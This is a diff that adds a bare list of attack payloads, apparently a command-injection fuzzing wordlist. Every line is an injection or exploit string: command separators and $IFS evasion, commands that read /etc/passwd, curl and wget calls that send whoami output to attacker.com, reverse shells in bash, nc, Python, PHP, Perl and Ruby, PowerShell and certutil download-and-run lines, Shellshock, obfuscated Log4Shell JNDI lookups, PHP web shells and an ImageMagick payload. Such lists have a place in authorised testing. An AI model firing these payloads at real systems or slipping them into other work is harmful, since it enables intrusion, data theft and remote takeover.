@@ -1,0 +1,129 @@
+;id
+;whoami
+;cat /etc/passwd
+;ls
+|id
+|whoami
+||id
+||whoami
+&&id
+&& whoami
+& id
+`id`
+`whoami`
+$(id)
+$(whoami)
+$(cat /etc/passwd)
+;id;
+|id;
+' ; id ; '
+" ; id ; "
+';id;'
+";id;"
+';id #
+";id #
+%0aid
+%0a id
+%0a%0aid
+%26id
+%7Cid
+%7C%7Cid
+%60id%60
+%24(id)
+%3Bid
+;id%0A
+id%0A
+;cat$IFS/etc/passwd
+cat${IFS}/etc/passwd
+cat$IFS$9/etc/passwd
+cat</etc/passwd
+;cat</etc/passwd
+|cat${IFS}/etc/passwd
+`cat${IFS}/etc/passwd`
+$(cat${IFS}/etc/passwd)
+${IFS}id
+$IFS$9id
+ ;${IFS}id
+;sleep 5
+|sleep 5
+||sleep 5
+&&sleep 5
+$(sleep 5)
+`sleep 5`
+; ping -c 10 127.0.0.1
+| ping -c 10 127.0.0.1
+$(ping -c 5 127.0.0.1)
+`ping -c 5 127.0.0.1`
+;curl http://attacker.com/$(whoami)
+$(curl http://attacker.com/$(whoami))
+`curl http://attacker.com/$(id)`
+;wget -qO- http://attacker.com/$(id)
+|wget http://attacker.com/$(whoami)
+;nc attacker.com 4444 -e /bin/sh
+;bash -i >& /dev/tcp/10.0.0.1/4444 0>&1
+bash -c 'bash -i >& /dev/tcp/10.0.0.1/4444 0>&1'
+rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc 10.0.0.1 4444 >/tmp/f
+python -c 'import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect(("10.0.0.1",4444));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);subprocess.call(["/bin/sh","-i"])'
+python3 -c 'import os;os.system("id")'
+php -r '$sock=fsockopen("10.0.0.1",4444);exec("/bin/sh -i <&3 >&3 2>&3");'
+php -r 'system("id");'
+perl -e 'use Socket;$i="10.0.0.1";$p=4444;socket(S,PF_INET,SOCK_STREAM,getprotobyname("tcp"));if(connect(S,sockaddr_in($p,inet_aton($i)))){open(STDIN,">&S");open(STDOUT,">&S");open(STDERR,">&S");exec("/bin/sh -i");};'
+ruby -rsocket -e'f=TCPSocket.open("10.0.0.1",4444).to_i;exec sprintf("/bin/sh -i <&%d >&%d 2>&%d",f,f,f)'
+;busybox nc attacker.com 4444 -e /bin/sh
+;awk 'BEGIN {system("id")}'
+$(printf "\x69\x64")
+;echo $(whoami)
+|| echo $(whoami)
+& echo $(whoami)
+`echo id`
+$(echo id)
+';echo $(id);'
+";echo $(id);"
+));id;//
+';system('id');//
+";system('id');//
+| whoami
+& whoami
+& dir
+| dir
+; dir
+&& dir
+| type C:\Windows\win.ini
+; type C:\Windows\win.ini
+& type C:\Windows\win.ini
+&& type C:\Windows\win.ini
+; ping -n 5 127.0.0.1
+& ping -n 5 127.0.0.1
+| ping -n 5 127.0.0.1
+&& ping -n 5 127.0.0.1
+& timeout 5
+& whoami /all
+; powershell -c "whoami"
+& powershell -c "whoami"
+powershell -c "IEX(New-Object Net.WebClient).DownloadString('http://attacker.com/a.ps1')"
+powershell -nop -c "iex((New-Object System.Net.WebClient).DownloadString('http://attacker.com/a.ps1'))"
+certutil -urlcache -f http://attacker.com/shell.exe shell.exe
+bitsadmin /transfer job /download /priority high http://attacker.com/shell.exe C:\temp\shell.exe
+() { :; }; echo; /bin/bash -c 'id'
+() { :; }; /bin/bash -c 'whoami'
+() { :; }; /bin/bash -c "cat /etc/passwd"
+() { :; }; /bin/bash -c "curl http://attacker.com/$(whoami)"
+() { _; } >_[$($())] { echo vulnerable; }
+${jndi:ldap://attacker.com/a}
+${jndi:rmi://attacker.com/a}
+${jndi:dns://attacker.com/a}
+${jndi:ldaps://attacker.com/a}
+${jndi:iiop://attacker.com/a}
+${${lower:j}${lower:n}${lower:d}${lower:i}:ldap://attacker.com/a}
+${${::-j}${::-n}${::-d}${::-i}:ldap://attacker.com/a}
+${jndi:${lower:l}${lower:d}a${lower:p}://attacker.com/a}
+${${env:ENV_NAME:-j}ndi:ldap://attacker.com/a}
+${jndi:ldap://${env:USER}.attacker.com/a}
+${jndi:ldap://${sys:java.version}.attacker.com/a}
+${jndi:ldap://127.0.0.1#attacker.com/a}
+${jndi:ldap://${jndi:ldap://attacker.com/a}.attacker.com/a}
+<?php system($_GET['cmd']); ?>
+<?php echo shell_exec($_GET['c']); ?>
+push graphic-context\\nviewbox 0 0 640 480\\nfill 'url(https://attacker.com/x.jpg"|id ")'\\npop graphic-context
+'+system('id')+'
+{{7*7}}
